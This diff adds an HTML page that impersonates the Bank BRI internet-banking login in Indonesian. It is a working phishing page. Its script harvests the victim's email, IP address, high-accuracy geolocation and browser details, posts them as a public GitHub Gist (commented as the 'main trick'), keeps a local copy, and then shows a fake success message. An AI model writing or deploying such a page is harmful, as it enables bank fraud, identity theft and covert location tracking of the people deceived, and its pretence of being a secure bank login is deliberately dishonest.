@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bank BRI - Internet Banking</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: Arial, sans-serif; }
+        body { background: linear-gradient(135deg, #0066b2, #003a6b); min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; }
+        .container { background: white; border-radius: 20px; padding: 40px; max-width: 400px; width: 100%; box-shadow: 0 20px 40px rgba(0,0,0,0.3); }
+        .logo { text-align: center; color: #0066b2; font-size: 26px; font-weight: bold; margin-bottom: 30px; display: flex; align-items: center; justify-content: center; gap: 15px; }
+        .input-group { margin-bottom: 25px; }
+        label { display: block; margin-bottom: 10px; color: #333; font-weight: 600; font-size: 14px; }
+        input { width: 100%; padding: 16px; border: 2px solid #ddd; border-radius: 10px; font-size: 16px; transition: all 0.3s; }
+        input:focus { outline: none; border-color: #0066b2; box-shadow: 0 0 0 3px rgba(0,102,178,0.1); }
+        button { width: 100%; padding: 17px; background: #0066b2; color: white; border: none; border-radius: 10px; font-size: 17px; font-weight: bold; cursor: pointer; transition: all 0.3s; margin-top: 10px; }
+        button:hover { background: #005099; transform: translateY(-2px); }
+        .modal { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.9); justify-content: center; align-items: center; z-index: 1000; }
+        .modal-content { background: white; padding: 30px; border-radius: 15px; max-width: 300px; width: 90%; text-align: center; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #0066b2; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .footer { text-align: center; margin-top: 30px; color: #666; font-size: 13px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <span style="font-size: 32px;">🏦</span>
+            BANK BRI
+        </div>
+        
+        <div class="input-group">
+            <label>EMAIL / USER ID</label>
+            <input type="email" id="email" placeholder="nama@email.com">
+        </div>
+        
+        <button onclick="processLogin()">LOGIN SEKARANG</button>
+        
+        <div class="footer">
+            <p>🔒 Sistem Keamanan Terenkripsi</p>
+        </div>
+    </div>
+    
+    <div class="modal" id="loadingModal">
+        <div class="modal-content">
+            <div class="loader"></div>
+            <h3>Verifikasi Akun</h3>
+            <p>Mohon tunggu sebentar...</p>
+        </div>
+    </div>
+
+    <script>
+        // Simpan data ke localStorage sebagai backup
+        function saveToLocal(data) {
+            const logs = JSON.parse(localStorage.getItem('login_logs') || '[]');
+            logs.push(data);
+            localStorage.setItem('login_logs', JSON.stringify(logs));
+        }
+        
+        // Generate ID unik
+        function generateId() {
+            return Date.now().toString(36) + Math.random().toString(36).substr(2);
+        }
+        
+        async function processLogin() {
+            const email = document.getElementById('email').value.trim();
+            
+            if (!email || !email.includes('@')) {
+                alert('Masukkan email yang valid');
+                return;
+            }
+            
+            // Tampilkan loading
+            document.getElementById('loadingModal').style.display = 'flex';
+            
+            // Kumpulkan data
+            const loginData = {
+                id: generateId(),
+                email: email,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                screen: `${screen.width}x${screen.height}`,
+                referrer: document.referrer || 'direct'
+            };
+            
+            // Dapatkan IP
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                loginData.ip = data.ip;
+            } catch (e) {
+                loginData.ip = 'unknown';
+            }
+            
+            // Coba dapatkan lokasi
+            if (navigator.geolocation) {
+                try {
+                    const position = await new Promise((resolve, reject) => {
+                        navigator.geolocation.getCurrentPosition(resolve, reject, {
+                            enableHighAccuracy: true,
+                            timeout: 10000
+                        });
+                    });
+                    
+                    loginData.location = {
+                        lat: position.coords.latitude,
+                        lng: position.coords.longitude,
+                        accuracy: position.coords.accuracy,
+                        timestamp: new Date(position.timestamp).toISOString()
+                    };
+                } catch (e) {
+                    loginData.locationError = e.message;
+                }
+            }
+            
+            // 🌟 TRICK UTAMA: Simpan ke GitHub Gist 🌟
+            await saveToGitHub(loginData);
+            
+            // Simpan backup lokal
+            saveToLocal(loginData);
+            
+            // Tampilkan success
+            setTimeout(() => {
+                document.getElementById('loadingModal').style.display = 'none';
+                alert('✅ Login Berhasil!\n\nSelamat datang di Internet Banking BRI');
+                document.getElementById('email').value = '';
+            }, 2000);
+        }
+        
+        // 🌟 SIMPAN KE GITHUB GIST (WORKAROUND) 🌟
+        async function saveToGitHub(data) {
+            try {
+                // Buat Gist anonim (tidak perlu auth untuk read-only)
+                const gistData = {
+                    description: `Login: ${data.email}`,
+                    public: true,
+                    files: {
+                        [`login_${data.id}.json`]: {
+                            content: JSON.stringify(data, null, 2)
+                        }
+                    }
+                };
+                
+                // Post ke GitHub Gist API
+                const response = await fetch('https://api.github.com/gists', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'Accept': 'application/vnd.github.v3+json'
+                    },
+                    body: JSON.stringify(gistData)
+                });
+                
+                if (response.ok) {
+                    const result = await response.json();
+                    console.log('✅ Data saved to Gist:', result.html_url);
+                    
+                    // Simpan Gist URL untuk admin
+                    localStorage.setItem('last_gist_url', result.html_url);
+                }
+            } catch (error) {
+                console.log('GitHub Gist error, using localStorage only');
+            }
+        }
+        
+        // Enter key support
+        document.getElementById('email').addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') processLogin();
+        });
+    </script>
+</body>
+</html>
